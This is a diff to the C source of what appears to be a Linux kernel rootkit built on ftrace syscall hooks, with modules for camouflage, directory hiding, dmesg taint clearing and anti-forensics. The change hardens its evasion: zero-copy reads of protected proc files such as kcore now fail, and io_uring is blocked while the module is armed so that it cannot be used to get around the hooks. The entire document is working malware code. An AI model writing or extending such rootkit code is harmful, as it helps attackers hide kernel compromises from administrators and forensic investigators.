@@ -4,6 +4,7 @@
 #include "../ftrace/hook_helper.h"
 #include "../include/boot_camouflage.h"
 #include "../include/hiding_directory_def.h"
+#include "../include/hiding_stat.h"       /* nch_unlock_active */
 #include "../include/clear_taint_dmesg.h"   /* is_blocked_proc_file: zero-copy source deny */
 
 /* is_antiforensic_path — returns true if file is a login/auth log that
@@ -1341,7 +1342,7 @@ static notrace asmlinkage ssize_t hooked_fd_transfer_common(const struct pt_regs
      * still returned the ELF header. */
     in_file = fget(in_fd);
     if (in_file) {
-        bool blocked = is_blocked_proc_file(in_file);
+        bool blocked = nch_proc_read_filtered(in_file);
         fput(in_file);
         if (blocked)
             return -ENOENT;
@@ -1416,7 +1417,7 @@ static notrace asmlinkage ssize_t hooked_copy_file_range_common(const struct pt_
      * content without ever entering __x64_sys_read. */
     in_file = fget(fd_in);
     if (in_file) {
-        bool blocked = is_blocked_proc_file(in_file);
+        bool blocked = nch_proc_read_filtered(in_file);
         fput(in_file);
         if (blocked)
             return -ENOENT;
@@ -1471,7 +1472,7 @@ static notrace asmlinkage ssize_t hooked_splice_common(const struct pt_regs *reg
     /* Source-fd deny: splice(in, off_in, out, off_out, len, flags). */
     in_file = fget(fd_in);
     if (in_file) {
-        bool blocked = is_blocked_proc_file(in_file);
+        bool blocked = nch_proc_read_filtered(in_file);
         fput(in_file);
         if (blocked)
             return -ENOENT;
@@ -1569,7 +1570,7 @@ static notrace asmlinkage ssize_t hooked_tee_common(const struct pt_regs *regs,
      * for symmetry with splice, though a kcore fd has no pipe ops. */
     in_file = fget(fd_in);
     if (in_file) {
-        bool blocked = is_blocked_proc_file(in_file);
+        bool blocked = nch_proc_read_filtered(in_file);
         fput(in_file);
         if (blocked)
             return -ENOENT;
@@ -1598,123 +1599,26 @@ static notrace asmlinkage ssize_t hooked_tee_ia32(const struct pt_regs *regs)
     return hooked_tee_common(regs, original_tee_ia32, true);
 }
 
-static DEFINE_SPINLOCK(cache_lock);
-static pid_t last_blocked_pid = 0;
-static unsigned long last_check_jiffies = 0;
-
-static bool process_has_protected_fd(void)
-{
-    struct files_struct *files;
-    struct fdtable *fdt;
-    struct file *file;
-    unsigned int i;
-    bool has_protected = false;
-    unsigned long flags;
-
-    files = current->files;
-    if (!files)
-        return false;
-
-    spin_lock_irqsave(&files->file_lock, flags);
-    
-    fdt = files_fdtable(files);
-    if (!fdt) {
-        spin_unlock_irqrestore(&files->file_lock, flags);
-        return false;
-    }
-    
-    for (i = 0; i < fdt->max_fds; i++) {
-        file = fdt->fd[i];
-        if (file) {
-            if (is_real_ftrace_enabled(file) || is_real_tracing_on(file)) {
-                has_protected = true;
-                break;
-            }
-        }
-    }
-    
-    spin_unlock_irqrestore(&files->file_lock, flags);
-    return has_protected;
-}
-
+/* A ring created before arming (or during the unlock window) would otherwise
+ * keep submitting SQEs through io_uring_enter, bypassing every syscall hook:
+ * IORING_OP_OPENAT never enters __x64_sys_openat, and READ/WRITE use
+ * ->read_iter/->write_iter. Block io_uring_enter itself while armed, not
+ * only rings that happen to hold a tracing fd. */
 static notrace asmlinkage long hooked_io_uring_enter(const struct pt_regs *regs)
 {
-    pid_t current_pid;
-    bool should_block = false;
-    unsigned long cache_flags;
-
+    if (!nch_unlock_active())
+        return -ENOSYS;
     if (!regs || !original_io_uring_enter)
         return -EINVAL;
-
-    current_pid = current->pid;
-
-    spin_lock_irqsave(&cache_lock, cache_flags);
-    if (current_pid == last_blocked_pid && 
-        time_before(jiffies, last_check_jiffies + HZ)) {
-        should_block = true;
-        spin_unlock_irqrestore(&cache_lock, cache_flags);
-    } else {
-        spin_unlock_irqrestore(&cache_lock, cache_flags);
-        
-        should_block = process_has_protected_fd();
-        
-        if (should_block) {
-            spin_lock_irqsave(&cache_lock, cache_flags);
-            last_blocked_pid = current_pid;
-            last_check_jiffies = jiffies;
-            spin_unlock_irqrestore(&cache_lock, cache_flags);
-        }
-    }
-
-    if (should_block)
-        return -EINVAL;
-
     return original_io_uring_enter(regs);
 }
 
 static notrace asmlinkage long hooked_io_uring_enter_ia32(const struct pt_regs *regs)
 {
-    unsigned int uring_fd;
-    unsigned int to_submit;
-    unsigned int min_complete;
-    unsigned int flags_param;
-    pid_t current_pid;
-    bool should_block = false;
-    unsigned long cache_flags;
-
-    if (!regs)
+    if (!nch_unlock_active())
+        return -ENOSYS;
+    if (!regs || !original_io_uring_enter2)
         return -EINVAL;
-    
-    if (!original_io_uring_enter2)
-        return -EINVAL;
-
-    uring_fd = regs->bx;
-    to_submit = regs->cx;
-    min_complete = regs->dx;
-    flags_param = regs->si;
-    current_pid = current->pid;
-
-    spin_lock_irqsave(&cache_lock, cache_flags);
-    if (current_pid == last_blocked_pid && 
-        time_before(jiffies, last_check_jiffies + HZ)) {
-        should_block = true;
-        spin_unlock_irqrestore(&cache_lock, cache_flags);
-    } else {
-        spin_unlock_irqrestore(&cache_lock, cache_flags);
-        
-        should_block = process_has_protected_fd();
-        
-        if (should_block) {
-            spin_lock_irqsave(&cache_lock, cache_flags);
-            last_blocked_pid = current_pid;
-            last_check_jiffies = jiffies;
-            spin_unlock_irqrestore(&cache_lock, cache_flags);
-        }
-    }
-
-    if (should_block)
-        return -EINVAL;
-
     return original_io_uring_enter2(regs);
 }
 
@@ -1934,7 +1838,7 @@ static notrace bool nch_zc_in_blocked(int fd)
 
     if (!file)
         return false;
-    blocked = is_blocked_proc_file(file);
+    blocked = nch_proc_read_filtered(file);
     fput(file);
     return blocked;
 }
@@ -2102,12 +2006,5 @@ notrace int hooks_write_init(void)
 
 notrace void hooks_write_exit(void)
 {
-    unsigned long flags;
-    
-    spin_lock_irqsave(&cache_lock, flags);
-    last_blocked_pid = 0;
-    last_check_jiffies = 0;
-    spin_unlock_irqrestore(&cache_lock, flags);
-    
     fh_remove_hooks(hooks, ARRAY_SIZE(hooks));
 }
